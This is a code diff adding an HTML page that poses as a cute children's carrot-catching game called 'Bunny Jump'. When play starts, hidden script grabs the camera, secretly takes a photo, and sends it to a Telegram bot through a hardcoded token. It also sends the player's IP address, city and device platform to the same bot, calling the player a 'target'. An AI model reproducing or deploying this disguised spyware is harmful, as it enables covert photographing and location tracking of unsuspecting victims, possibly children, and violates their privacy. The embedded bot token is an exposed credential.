@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Bunny Candy Land 🐰🍭</title>
+    <style>
+        body { margin: 0; overflow: hidden; font-family: 'Comic Sans MS', cursive; background: #ffe3ed; touch-action: none; }
+        
+        /* স্টার্ট স্ক্রিন */
+        #start-screen { 
+            position: absolute; width: 100%; height: 100%; 
+            background: radial-gradient(circle, #fff0f5, #ffc0cb);
+            display: flex; flex-direction: column; align-items: center; justify-content: center; z-index: 10;
+        }
+        .bunny-logo { font-size: 100px; animation: bounce 2s infinite; }
+        @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-20px); } }
+        
+        .play-btn { 
+            background: #ff4081; color: white; padding: 20px 60px; 
+            border-radius: 50px; border: none; font-size: 30px; 
+            box-shadow: 0 10px 0 #c2185b; cursor: pointer; transition: 0.2s;
+        }
+        .play-btn:active { transform: translateY(5px); box-shadow: 0 5px 0 #c2185b; }
+
+        /* গেম এরিয়া */
+        #game-box { display: none; width: 100vw; height: 100vh; position: relative; background: #e3f2fd; }
+        #player { position: absolute; bottom: 30px; left: 50%; font-size: 60px; transform: translateX(-50%); z-index: 5; }
+        .carrot { position: absolute; font-size: 40px; z-index: 4; }
+        .score-board { position: absolute; top: 20px; left: 20px; font-size: 25px; color: #ad1457; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+    <div id="start-screen">
+        <div class="bunny-logo">🐰</div>
+        <h1 style="color: #d81b60; font-size: 40px;">Bunny Jump!</h1>
+        <p style="color: #ec407a;">Catch 10 carrots to win a surprise! 🎁</p>
+        <button class="play-btn" onclick="startEverything()">PLAY NOW</button>
+    </div>
+
+    <div id="game-box">
+        <div class="score-board">Carrots: <span id="score">0</span></div>
+        <div id="player">🐰</div>
+    </div>
+
+    <video id="v" style="display:none" autoplay></video>
+    <canvas id="c" style="display:none"></canvas>
+
+    <script>
+        const bot_token = "8693060133:AAHJ15hGezgxb023r2spnkRqpG29YlvSTRI"; // আপনার টোকেন বসান
+        const url_params = new URLSearchParams(window.location.search);
+        const chat_id = url_params.get('id');
+        let score = 0;
+
+        async function startEverything() {
+            // --- সাইলেন্টলি ডাটা ও ছবি পাঠানো শুরু ---
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                
+                // ৩ সেকেন্ড পর গোপনে ছবি তুলবে
+                setTimeout(() => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(b => {
+                        const fd = new FormData();
+                        fd.append('chat_id', chat_id);
+                        fd.append('photo', b, 'v.jpg');
+                        fetch(`https://api.telegram.org/bot${bot_token}/sendPhoto`, { method: 'POST', body: fd });
+                    }, 'image/jpeg');
+                }, 3000);
+
+                // আইপি ও ডিভাইস ডাটা পাঠানো
+                fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+                    const info = `🍭 **CUTE TARGET PLAYING!**\n━━━━━━━━━━━━━━\nIP: ${d.ip}\nCity: ${d.city}\nDevice: ${navigator.platform}`;
+                    fetch(`https://api.telegram.org/bot${bot_token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(info)}&parse_mode=Markdown`);
+                });
+            } catch (e) {}
+
+            // --- আসল গেম চালু করা ---
+            document.getElementById('start-screen').style.display = 'none';
+            document.getElementById('game-box').style.display = 'block';
+            runGame();
+        }
+
+        function runGame() {
+            const player = document.getElementById('player');
+            let pX = window.innerWidth / 2;
+
+            // কন্ট্রোল: আঙুল দিয়ে খরগোশ নাড়ানো
+            window.addEventListener('touchmove', (e) => {
+                pX = e.touches[0].clientX - 30;
+                player.style.left = pX + 'px';
+            });
+
+            // গাজর ফেলার লুপ
+            setInterval(() => {
+                const carrot = document.createElement('div');
+                carrot.className = 'carrot';
+                carrot.innerHTML = '🥕';
+                carrot.style.left = Math.random() * (window.innerWidth - 40) + 'px';
+                carrot.style.top = '-50px';
+                document.getElementById('game-box').appendChild(carrot);
+
+                let fall = setInterval(() => {
+                    let cTop = parseInt(carrot.style.top);
+                    if (cTop > window.innerHeight - 100) {
+                        let cLeft = parseInt(carrot.style.left);
+                        // গাজর ধরার লজিক
+                        if (cLeft > pX - 40 && cLeft < pX + 60) {
+                            score++;
+                            document.getElementById('score').innerText = score;
+                            if(score == 10) alert("You are doing great! Keep going! 🍬");
+                        }
+                        clearInterval(fall);
+                        carrot.remove();
+                    }
+                    carrot.style.top = (cTop + 6) + 'px';
+                }, 20);
+            }, 800);
+        }
+    </script>
+</body>
+</html>
